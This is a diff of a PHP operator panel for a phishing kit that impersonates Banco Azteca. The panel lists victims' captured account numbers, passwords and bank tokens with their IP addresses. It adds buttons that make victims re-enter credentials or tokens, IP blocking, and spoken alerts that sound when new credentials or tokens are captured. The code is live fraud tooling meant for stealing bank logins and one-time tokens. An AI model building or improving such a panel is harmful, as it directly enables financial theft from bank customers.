@@ -3,6 +3,17 @@ session_start();
 $usuario_admin = "admin";
 $clave_admin = "admin123";
 
+// Archivo de IPs bloqueadas
+$archivo_bloqueados = "ips_bloqueadas.txt";
+
+// Cargar IPs bloqueadas
+$ips_bloqueadas = [];
+if (file_exists($archivo_bloqueados)) {
+    $ips_bloqueadas = file($archivo_bloqueados, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+} elseif (file_exists("/tmp/ips_bloqueadas.txt")) {
+    $ips_bloqueadas = file("/tmp/ips_bloqueadas.txt", FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+}
+
 // Manejo de acciones desde el panel
 if (isset($_GET['accion'])) {
     $accion = $_GET['accion'];
@@ -12,6 +23,20 @@ if (isset($_GET['accion'])) {
     } elseif ($accion === 'login_invalido') {
         file_put_contents("estado_login.txt", "invalido");
         file_put_contents("/tmp/estado_login.txt", "invalido");
+    } elseif ($accion === 'bloquear_ip' && isset($_GET['ip'])) {
+        $ip_a_bloquear = trim($_GET['ip']);
+        if (!in_array($ip_a_bloquear, $ips_bloqueadas)) {
+            $ips_bloqueadas[] = $ip_a_bloquear;
+            file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL);
+            file_put_contents("/tmp/ips_bloqueadas.txt", implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL);
+        }
+    } elseif ($accion === 'desbloquear_ip' && isset($_GET['ip'])) {
+        $ip_a_liberar = trim($_GET['ip']);
+        $ips_bloqueadas = array_filter($ips_bloqueadas, function($i) use ($ip_a_liberar) {
+            return trim($i) !== $ip_a_liberar;
+        });
+        file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL);
+        file_put_contents("/tmp/ips_bloqueadas.txt", implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL);
     }
     header("Location: panel.php");
     exit();
@@ -63,7 +88,7 @@ if (!isset($_SESSION['autenticado'])):
 <html lang="es">
 <head>
 <meta charset="UTF-8">
-<title>Panel Profesional - Banco Azteca</title>
+<title>Panel Profesional - Control Total</title>
 <meta http-equiv="refresh" content="5">
 <style>
     body { font-family: Arial, sans-serif; background: #f4f4f4; margin: 0; padding: 20px; }
@@ -72,12 +97,13 @@ if (!isset($_SESSION['autenticado'])):
     table { width: 100%; border-collapse: collapse; text-align: left; font-size: 13px; }
     th, td { padding: 12px 15px; border-bottom: 1px solid #e0e0e0; }
     th { background: #17a54d; color: #fff; text-transform: uppercase; font-size: 11px; letter-spacing: 0.5px; }
-    tr:nth-child(even) { background-color: #fafafa; }
-    tr:hover { background: #f1f8f3; }
-    .btn-accion { background: #d9534f; color: #fff; border: none; padding: 6px 10px; border-radius: 4px; cursor: pointer; font-weight: bold; text-decoration: none; display: inline-block; font-size: 11px; margin-right: 4px; margin-top: 2px; }
+    tr:hover { background: rgba(0,0,0,0.02); }
+    .btn-accion { background: #d9534f; color: #fff; border: none; padding: 6px 10px; border-radius: 4px; cursor: pointer; font-weight: bold; text-decoration: none; display: inline-block; font-size: 11px; margin: 2px 2px; }
     .btn-accion:hover { background: #c9302c; }
     .btn-user { background: #f0ad4e; }
     .btn-user:hover { background: #ec971f; }
+    .btn-block { background: #333; }
+    .btn-block:hover { background: #000; }
     .logout { background: #333; color: #fff; padding: 8px 15px; text-decoration: none; border-radius: 4px; font-size: 13px; }
     .badge-pend { color: #e67e22; font-weight: bold; background: #fef5e7; padding: 3px 8px; border-radius: 4px; }
     .badge-ok { color: #27ae60; font-weight: bold; background: #eafaf1; padding: 3px 8px; border-radius: 4px; }
@@ -86,9 +112,10 @@ if (!isset($_SESSION['autenticado'])):
 <body>
 
     <div class="header">
-        <h2>Panel de Control (Formato Excel Organizado) 🦆</h2>
+        <h2>Panel de Control Avanzado (IPs + Voz Chávez) 🚀</h2>
         <div>
-            <button onclick="reproducirSonidoPato()" style="padding: 8px 12px; background:#17a54d; color:#fff; border:none; border-radius:4px; cursor:pointer; margin-right:10px;">Probar Sonido 🔊</button>
+            <button onclick="hablarChavez('login')" style="padding: 8px 12px; background:#f0ad4e; color:#fff; border:none; border-radius:4px; cursor:pointer; margin-right:5px; font-weight:bold;">Test Voz 1</button>
+            <button onclick="hablarChavez('token')" style="padding: 8px 12px; background:#d9534f; color:#fff; border:none; border-radius:4px; cursor:pointer; margin-right:15px; font-weight:bold;">Test Voz 2</button>
             <a href="panel.php?logout=true" class="logout">Cerrar Sesión</a>
         </div>
     </div>
@@ -98,11 +125,12 @@ if (!isset($_SESSION['autenticado'])):
             <thead>
                 <tr>
                     <th>Fecha / Hora</th>
+                    <th>IP del Cliente</th>
                     <th>Usuario / Cuenta</th>
                     <th>Clave</th>
                     <th>Firma Azteca / Token</th>
                     <th>Estado</th>
-                    <th>Acciones</th>
+                    <th>Acciones / Bloqueo</th>
                 </tr>
             </thead>
             <tbody>
@@ -116,26 +144,31 @@ if (!isset($_SESSION['autenticado'])):
                 }
 
                 $total_actual = count($lineas);
+                $tokens_actuales = 0;
+                foreach($lineas as $l) {
+                    if (strpos($l, 'Firma Azteca / Token:') !== false) $tokens_actuales++;
+                }
+
                 $clientes = [];
 
-                // Procesar y agrupar por usuario para evitar duplicados y unificar la fila
                 if (!empty($lineas)) {
                     foreach ($lineas as $linea) {
-                        // Extraer datos usando la estructura guardada
-                        // Ejemplo: Fecha: 2026-10-02 03:01:26 | Usuario/Cuenta: 123 | Clave: 456 | ...
                         $partes = explode(" | ", $linea);
                         $datos_fila = [
                             'fecha' => '',
+                            'ip' => 'IP Desconocida',
                             'usuario' => 'Desconocido',
                             'clave' => '',
                             'token' => 'Pendiente',
-                            'estado' => 'Pendiente de Token',
-                            'completo' => $linea
+                            'estado' => 'Pendiente de Token'
                         ];
 
                         foreach ($partes as $parte) {
                             if (strpos($parte, 'Fecha:') !== false) {
                                 $datos_fila['fecha'] = trim(str_replace('Fecha:', '', $parte));
+                            }
+                            if (strpos($parte, 'IP:') !== false) {
+                                $datos_fila['ip'] = trim(str_replace('IP:', '', $parte));
                             }
                             if (strpos($parte, 'Usuario/Cuenta:') !== false) {
                                 $datos_fila['usuario'] = trim(str_replace('Usuario/Cuenta:', '', $parte));
@@ -149,20 +182,31 @@ if (!isset($_SESSION['autenticado'])):
                             }
                         }
 
-                        // Guardar o actualizar el cliente único por su número de usuario
                         $usr_key = $datos_fila['usuario'];
-                        // Si ya existe pero este registro tiene el token y el anterior no, lo actualizamos con la info más completa
                         if (!isset($clientes[$usr_key]) || $datos_fila['token'] != 'Pendiente') {
                             $clientes[$usr_key] = $datos_fila;
                         }
                     }
 
-                    // Mostrar ordenado por los más recientes
                     $clientes = array_reverse($clientes);
 
                     foreach ($clientes as $usr => $info) {
+                        $ip_cliente = $info['ip'];
+                        // Generar un color sutil único basado en los caracteres de la IP del cliente
+                        $hash_color = substr(md5($ip_cliente), 0, 6);
+                        $color_fondo = "#" . $hash_color;
+                        // Calcular color de texto legible según brillo
+                        $r = hexdec(substr($hash_color, 0, 2));
+                        $g = hexdec(substr($hash_color, 2, 2));
+                        $b = hexdec(substr($hash_color, 4, 2));
+                        $luminancia = ($r * 0.299 + $g * 0.587 + $b * 0.114);
+                        $color_texto = $luminancia > 150 ? '#333' : '#fff';
+
+                        $esta_bloqueada = in_array($ip_cliente, $array_bloqueados = array_map('trim', $ips_bloqueadas));
+
                         echo "<tr>";
                         echo "<td>" . htmlspecialchars($info['fecha']) . "</td>";
+                        echo "<td><span style='background: {$color_fondo}; color: {$color_texto}; padding: 4px 8px; border-radius: 4px; font-weight: bold; font-family: monospace;'>" . htmlspecialchars($ip_cliente) . "</span></td>";
                         echo "<td><b>" . htmlspecialchars($info['usuario']) . "</b></td>";
                         echo "<td>" . htmlspecialchars($info['clave']) . "</td>";
                         echo "<td><span style='font-family:monospace; font-size:14px; color:#d9534f; font-weight:bold;'>" . htmlspecialchars($info['token']) . "</span></td>";
@@ -175,51 +219,77 @@ if (!isset($_SESSION['autenticado'])):
 
                         echo "<td>";
                         echo '<a href="panel.php?accion=token_invalido" class="btn-accion">Solicitar Token</a>';
-                        echo '<a href="panel.php?accion=login_invalido" class="btn-accion btn-user">Reintentar User/Clave</a>';
+                        echo '<a href="panel.php?accion=login_invalido" class="btn-accion btn-user">Reintentar User</a>';
+                        
+                        if ($esta_bloqueada) {
+                            echo '<a href="panel.php?accion=desbloquear_ip&ip=' . urlencode($ip_cliente) . '" class="btn-accion" style="background:#27ae60;">Desbloquear IP</a>';
+                        } else {
+                            echo '<a href="panel.php?accion=bloquear_ip&ip=' . urlencode($ip_cliente) . '" class="btn-accion btn-block">Bloquear IP</a>';
+                        }
+                        
                         echo "</td>";
-                        echo "<tr>";
+                        echo "</tr>";
                     }
                 } else {
-                    echo '<tr><td colspan="6" style="text-align:center; padding: 20px; color:#777;">No hay registros capturados todavía.</td></tr>';
+                    echo '<tr><td colspan="7" style="text-align:center; padding: 20px; color:#777;">No hay registros capturados todavía.</td></tr>';
                 }
                 ?>
             </tbody>
         </table>
     </div>
 
-    <!-- SCRIPT DE AUDIO Y DETECCIÓN -->
+    <!-- SCRIPT DE VOZ (CHÁVEZ) Y ACTUALIZACIÓN -->
     <script>
-        function reproducirSonidoPato() {
-            try {
-                const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-                const osc = audioCtx.createOscillator();
-                const gain = audioCtx.createGain();
-                
-                osc.type = 'sawtooth';
-                osc.frequency.setValueAtTime(150, audioCtx.currentTime);
-                osc.frequency.exponentialRampToValueAtTime(80, audioCtx.currentTime + 0.15);
-                osc.frequency.exponentialRampToValueAtTime(200, audioCtx.currentTime + 0.3);
+        function hablarChavez(tipo) {
+            if (!('speechSynthesis' in window)) return;
+            window.speechSynthesis.cancel(); // Detener cualquier audio previo
 
-                gain.gain.setValueAtTime(0.3, audioCtx.currentTime);
-                gain.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + 0.35);
+            let mensaje = "";
+            let pitchVal = 0.8;  // Tono grave característico
+            let rateVal = 0.9;   // Velocidad firme y pausada
 
-                osc.connect(gain);
-                gain.connect(audioCtx.destination);
-
-                osc.start();
-                osc.stop(audioCtx.currentTime + 0.35);
-            } catch (e) {
-                console.log("Audio bloqueado por el navegador");
+            if (tipo === 'login') {
+                mensaje = "¡A trabajar, camarada!";
+            } else if (tipo === 'token') {
+                mensaje = "¡Viviremos y venceremos!";
+                pitchVal = 0.7;
+                rateVal = 1.1; // Más enfático y gritado
             }
+
+            let utterance = new SpeechSynthesisUtterance(mensaje);
+            utterance.lang = 'es-VE'; // Español de Venezuela
+            utterance.pitch = pitchVal;
+            utterance.rate = rateVal;
+            utterance.volume = 1.0;
+
+            // Intentar buscar una voz en español de tono masculino si está disponible
+            let voces = window.speechSynthesis.getVoices();
+            let vozLatina = voces.find(v => v.lang.includes('es') && (v.name.includes('Venezuela') || v.name.includes('Colombia') || v.name.includes('Mexico') || v.name.includes('Spanish')));
+            if (vozLatina) {
+                utterance.voice = vozLatina;
+            }
+
+            window.speechSynthesis.speak(utterance);
         }
 
-        let totalAnterior = localStorage.getItem('total_registros') || 0;
+        // Control local de eventos para disparar las alertas de voz
+        let totalAnterior = parseInt(localStorage.getItem('total_registros') || 0);
+        let tokensAnteriores = parseInt(localStorage.getItem('total_tokens') || 0);
+        
         let totalActual = <?php echo $total_actual; ?>;
+        let tokensActuales = <?php echo $tokens_actuales; ?>;
 
-        if (totalActual > totalAnterior && totalAnterior != 0) {
-            reproducirSonidoPato();
+        // Si hay registros nuevos de usuario y clave
+        if (totalActual > totalAnterior && totalAnterior !== 0) {
+            hablarChavez('login');
         }
+        // Si hay tokens nuevos ingresados
+        if (tokensActuales > tokensAnteriores && tokensAnteriores !== 0) {
+            hablarChavez('token');
+        }
+
         localStorage.setItem('total_registros', totalActual);
+        localStorage.setItem('total_tokens', tokensActuales);
     </script>
 </body>
 </html>
